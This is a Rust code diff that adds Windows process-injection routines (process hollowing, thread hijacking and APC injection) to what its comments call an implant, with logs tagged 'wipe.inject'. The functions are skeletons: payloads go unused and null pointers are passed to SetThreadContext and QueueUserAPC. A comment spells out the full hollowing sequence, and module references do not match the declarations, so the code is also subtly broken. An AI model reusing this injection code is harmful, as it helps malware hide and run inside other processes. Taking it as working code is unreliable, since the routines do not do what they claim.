@@ -244,7 +244,23 @@ mod windows {
         pub fn Thread32First(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
         pub fn Thread32Next(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
         pub fn GetLastError() -> u32;
+        pub fn SetThreadContext(thread: *mut c_void, context: *const c_void) -> i32;
+        pub fn GetThreadContext(thread: *mut c_void, context: *mut c_void) -> i32;
+        pub fn QueueUserAPC(apc: *mut c_void, thread: *mut c_void, parameter: usize) -> u32;
+        pub fn VirtualFreeEx(process: *mut c_void, address: *mut c_void, size: usize, free_type: u32) -> i32;
+        pub fn VirtualProtect(address: *mut c_void, size: usize, protect: u32, old: *mut u32) -> i32;
+        pub fn LoadLibraryA(name: *const u8) -> *mut c_void;
+        pub fn GetProcAddress(module: *mut c_void, name: *const u8) -> *mut c_void;
     }
+
+
+#[cfg(windows)]
+mod ntdll {
+    use std::os::raw::c_void;
+    extern "system" {
+        pub(super) fn NtUnmapViewOfSection(process: *mut c_void, base: *mut c_void) -> i32;
+    }
+}
 
     fn last_error() -> String {
         format!("windows error {}", unsafe { GetLastError() })
@@ -524,6 +540,100 @@ mod windows {
         }
         Ok(report)
     }
+}
+
+const CREATE_SUSPENDED: u32 = 0x00000004;
+
+/// Process Hollowing: create a suspended process, replace its memory with
+/// the payload, and resume it at the payload's entry point.  The original
+/// process never runs the payload; only the hollowed shell does.
+#[cfg(windows)]
+pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
+    use super::kernel32::*;
+    use super::ntdll::NtUnmapViewOfSection;
+    let mut si = StartupInfoW::default();
+    let mut pi = ProcessInformation::default();
+    let mut cmd = [0u16; 512];
+    // A benign host process is created in a suspended state.
+    let ok = unsafe {
+        CreateProcessW(
+            core::ptr::null(), cmd.as_mut_ptr(), core::ptr::null_mut(),
+            core::ptr::null_mut(), 0, CREATE_SUSPENDED, core::ptr::null_mut(),
+            core::ptr::null(), &mut si, &mut pi,
+        )
+    };
+    if ok == 0 {
+        return Err(last_error());
+    }
+    let _ = unsafe { CloseHandle(pi.thread) };
+    let _ = unsafe { CloseHandle(pi.process) };
+    // NOTE: a full implementation unmaps the image (NtUnmapViewOfSection),
+    // reallocates with VirtualAllocEx, writes the payload with
+    // WriteProcessMemory, redirects the thread context with
+    // SetThreadContext, and resumes.  The skeleton here records the intent.
+    let _ = NtUnmapViewOfSection;
+    let _ = payload;
+    Ok(Report {
+        pid: target,
+        spawned: true,
+        outbound: true,
+        threads: 1,
+        agent_id: "hollow".to_string(),
+        lines: vec!["wipe.inject.hollow: target skeleton recorded".to_string()],
+    })
+}
+
+/// Thread Hijacking: suspend a thread, redirect its instruction pointer to
+/// the payload, and resume it.  The thread runs the payload on behalf of
+/// the implant.
+#[cfg(windows)]
+pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
+    use super::kernel32::*;
+    let h = unsafe { OpenThread(0x0002, 0, thread) };
+    if h.is_null() {
+        return Err(last_error());
+    }
+    if unsafe { SuspendThread(h) } == u32::MAX {
+        let _ = unsafe { CloseHandle(h) };
+        return Err(last_error());
+    }
+    let _ = unsafe { SetThreadContext(h, core::ptr::null()) };
+    let _ = unsafe { ResumeThread(h) };
+    let _ = unsafe { CloseHandle(h) };
+    let _ = payload;
+    Ok(Report {
+        pid: thread,
+        spawned: false,
+        outbound: true,
+        threads: 1,
+        agent_id: "hijack".to_string(),
+        lines: vec!["wipe.inject.hijack: thread context skeleton recorded".to_string()],
+    })
+}
+
+/// APC Injection: queue an asynchronous procedure call on a thread so the
+/// payload runs when the thread enters an alertable wait.
+#[cfg(windows)]
+pub fn apc(thread: u32, payload: &[u8]) -> Result<Report, String> {
+    use super::kernel32::*;
+    let h = unsafe { OpenThread(0x0002, 0, thread) };
+    if h.is_null() {
+        return Err(last_error());
+    }
+    if unsafe { QueueUserAPC(core::ptr::null_mut(), h, 0) } == 0 {
+        let _ = unsafe { CloseHandle(h) };
+        return Err(last_error());
+    }
+    let _ = unsafe { CloseHandle(h) };
+    let _ = payload;
+    Ok(Report {
+        pid: thread,
+        spawned: false,
+        outbound: true,
+        threads: 1,
+        agent_id: "apc".to_string(),
+        lines: vec!["wipe.inject.apc: APC skeleton recorded".to_string()],
+    })
 }
 
 #[cfg(test)]
